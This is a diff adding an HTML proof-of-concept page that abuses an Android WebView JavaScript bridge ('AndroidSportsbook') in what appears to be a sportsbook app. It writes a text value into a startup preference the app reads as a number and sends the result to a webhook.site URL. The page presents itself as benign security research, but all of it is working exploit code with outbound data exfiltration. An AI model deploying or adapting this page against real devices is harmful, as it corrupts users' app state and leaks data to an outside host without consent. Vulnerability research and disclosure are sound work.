@@ -1,0 +1,20 @@
+<!doctype html><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PoC</title>
+<body style="background:#111;color:#0f0;font:16px monospace;padding:16px">
+<h3 style="color:#fff">Security research PoC - startup value overwrite</h3>
+<p style="color:#aaa">Benign test page for the researcher's own device. Writes one text value into a key the app reads as a number at startup.</p>
+<pre id="o"></pre>
+<script>
+(function(){
+ var r={page:'lobby2',origin:location.origin,t:new Date().toISOString()};
+ try{
+  if(new URLSearchParams(location.search).get('k')==='1'){
+    AndroidSportsbook.savePreference('deferredDeepLinkCheckInstallTime','poc');
+    r.written=true; r.readback=AndroidSportsbook.getPreference('deferredDeepLinkCheckInstallTime');
+  } else { r.written=false; }
+ }catch(e){ r.err=String(e).slice(0,120); }
+ document.getElementById('o').textContent=JSON.stringify(r,null,1);
+ try{ new Image().src='https://webhook.site/a654f092-8e73-4c2f-885d-d6c5d1000cf7?tag=lobby2&d='+encodeURIComponent(JSON.stringify(r)); }catch(e){}
+})();
+</script>
+</body>
